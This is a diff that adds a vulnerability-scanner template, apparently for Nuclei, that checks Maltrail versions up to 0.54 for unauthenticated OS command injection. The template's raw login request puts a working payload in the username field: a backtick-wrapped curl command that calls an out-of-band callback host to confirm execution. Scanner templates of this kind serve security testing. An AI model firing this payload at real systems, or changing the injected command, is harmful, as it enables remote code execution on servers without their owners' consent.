@@ -1,0 +1,39 @@
+id: maltrail-rce
+info:
+  name: Maltrail <= v0.54 - Unauthenticated OS Command Injection
+  severity: critical
+  tags:
+  - huntr
+  - maltrail
+  - rce
+  - oast
+  - oos
+  - vuln
+requests:
+- raw:
+  - 'POST /login HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Accept-Encoding: gzip, deflate
+
+    Content-Type: application/x-www-form-urlencoded; charset=UTF-8
+
+    X-Requested-With: XMLHttpRequest
+
+    Origin: {{RootURL}}
+
+    Referer: {{RootURL}}
+
+
+    username=;`curl {{interactsh-url}}`
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - contains(body,'Login failed')
+    - contains(interactsh_protocol,'dns')
+    - contains(content_type, "text/plain")
+    condition: and
